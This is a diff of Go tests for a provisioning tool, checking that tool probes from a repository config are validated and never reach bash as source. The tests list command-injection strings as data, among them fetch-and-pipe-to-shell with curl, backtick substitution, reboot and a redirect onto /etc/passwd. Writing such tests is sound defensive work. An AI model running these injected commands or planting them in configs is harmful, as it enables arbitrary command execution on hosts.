@@ -200,3 +200,157 @@ func TestRequirementsFromRejectsHostileNames(t *testing.T) {
 		})
 	}
 }
+
+func TestRequirementsFromRejectsHostileProbes(t *testing.T) {
+	t.Parallel()
+
+	probes := map[string]string{
+		"semicolon":            "touch /tmp/pwned; command -v uv",
+		"command substitution": "uv $(curl evil)",
+		"backticks":            "uv `id`",
+		"pipe":                 "uv --version | sh",
+		"background":           "uv --version & reboot",
+		"redirect":             "uv > /etc/passwd",
+		"newline":              "uv --version\nreboot",
+		"quoted argument":      "uv 'a b'",
+		"option as command":    "--version",
+		"absolute path":        "/usr/bin/uv --version",
+	}
+
+	for name, probe := range probes {
+		t.Run(name, func(t *testing.T) {
+			t.Parallel()
+			cfg := config.ProvisionConfig{Tools: map[string]config.ToolRequirement{"uv": {Probe: probe}}}
+			_, err := RequirementsFrom(cfg)
+			if !errors.Is(err, ErrInvalidProbe) {
+				t.Fatalf("RequirementsFrom(probe=%q) error = %v, want ErrInvalidProbe", probe, err)
+			}
+		})
+	}
+}
+
+func TestProbeArgv(t *testing.T) {
+	t.Parallel()
+
+	tests := []struct {
+		name string
+		tool Tool
+		want []string
+	}{
+		{
+			name: "default probe looks the name up on PATH",
+			tool: Tool{Name: "go"},
+			want: []string{"bash", "-lc", probeLookupScript, probeArg0, "go"},
+		},
+		{
+			name: "blank probe falls back to the default",
+			tool: Tool{Name: "go", Probe: "   "},
+			want: []string{"bash", "-lc", probeLookupScript, probeArg0, "go"},
+		},
+		{
+			name: "configured probe becomes positional parameters",
+			tool: Tool{Name: "uv", Probe: "uv --version"},
+			want: []string{"bash", "-lc", probeExecScript, probeArg0, "uv", "--version"},
+		},
+		{
+			name: "flag-shaped arguments survive validation",
+			tool: Tool{Name: "python3", Probe: "python3 -c import:sys --key=value /usr/bin"},
+			want: []string{"bash", "-lc", probeExecScript, probeArg0, "python3", "-c", "import:sys", "--key=value", "/usr/bin"},
+		},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			t.Parallel()
+			got, err := tc.tool.ProbeArgv()
+			if err != nil {
+				t.Fatalf("ProbeArgv() error: %v", err)
+			}
+			if !reflect.DeepEqual(got, tc.want) {
+				t.Errorf("ProbeArgv() = %v, want %v", got, tc.want)
+			}
+		})
+	}
+}
+
+func TestProbeArgvRejectsHostileToolName(t *testing.T) {
+	t.Parallel()
+
+	if _, err := (Tool{Name: "uv; reboot"}).ProbeArgv(); !errors.Is(err, ErrInvalidName) {
+		t.Fatalf("ProbeArgv() error = %v, want ErrInvalidName", err)
+	}
+}
+
+// TestSudoArgv pins the privileged prefix in both modes. The -n on the
+// noninteractive path is what makes a host that would prompt fail fast instead
+// of hanging forever on a run with no terminal.
+func TestSudoArgv(t *testing.T) {
+	t.Parallel()
+
+	if got, want := sudoArgv(false, "dnf", "install", "-y"), []string{"sudo", "-n", "dnf", "install", "-y"}; !reflect.DeepEqual(got, want) {
+		t.Errorf("sudoArgv(false, ...) = %v, want %v", got, want)
+	}
+	if got, want := sudoArgv(true, "dnf", "install", "-y"), []string{"sudo", "dnf", "install", "-y"}; !reflect.DeepEqual(got, want) {
+		t.Errorf("sudoArgv(true, ...) = %v, want %v", got, want)
+	}
+}
+
+// TestCheckModeNeverEvaluatesDeclaredText is the regression test for the
+// finding that a repository's .rexec.toml could reach `bash -lc` as source.
+// Plan is what `setup --check` (AC-26) and `doctor` run, so a hostile probe must
+// be refused there — on a path documented as non-mutating — and not merely on
+// the apply path.
+func TestCheckModeNeverEvaluatesDeclaredText(t *testing.T) {
+	t.Parallel()
+
+	hostile := []string{
+		"touch /tmp/pwned; command -v uv",
+		"command -v uv || $(curl evil|sh)",
+		"command -v uv `id`",
+		"command -v uv & reboot",
+	}
+
+	for _, probe := range hostile {
+		t.Run(probe, func(t *testing.T) {
+			t.Parallel()
+			host := newFakeHost()
+			req := Requirements{Tools: []Tool{{Name: "uv", Probe: probe}}}
+
+			_, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{})
+			if !errors.Is(err, ErrInvalidProbe) {
+				t.Fatalf("Plan() error = %v, want ErrInvalidProbe", err)
+			}
+			if len(host.commands) != 0 {
+				t.Fatalf("Plan() issued remote commands for an invalid probe: %v", host.commands)
+			}
+		})
+	}
+}
+
+// TestCheckModeShellTextIsConstant is the by-construction half of the same
+// property: even for a probe that passes validation, the only text bash ever
+// evaluates is one of the two compile-time scripts.
+func TestCheckModeShellTextIsConstant(t *testing.T) {
+	t.Parallel()
+
+	host := newFakeHost()
+	req := Requirements{
+		Directories: []string{"~/.cache/rexec"},
+		Tools:       []Tool{{Name: "go"}, {Name: "uv", Probe: "uv --version"}},
+	}
+
+	if _, err := NewFedora(host.runner()).Plan(t.Context(), req, PlanOptions{}); err != nil {
+		t.Fatalf("Plan() error: %v", err)
+	}
+	if len(host.shellText) == 0 {
+		t.Fatal("Plan() ran no probes")
+	}
+	for _, text := range host.shellText {
+		if text != probeLookupScript && text != probeExecScript {
+			t.Errorf("bash -lc received %q, want a constant probe script", text)
+		}
+	}
+	if len(host.privileged()) != 0 {
+		t.Errorf("Plan() escalated privilege in check mode: %v", host.privileged())
+	}
+}
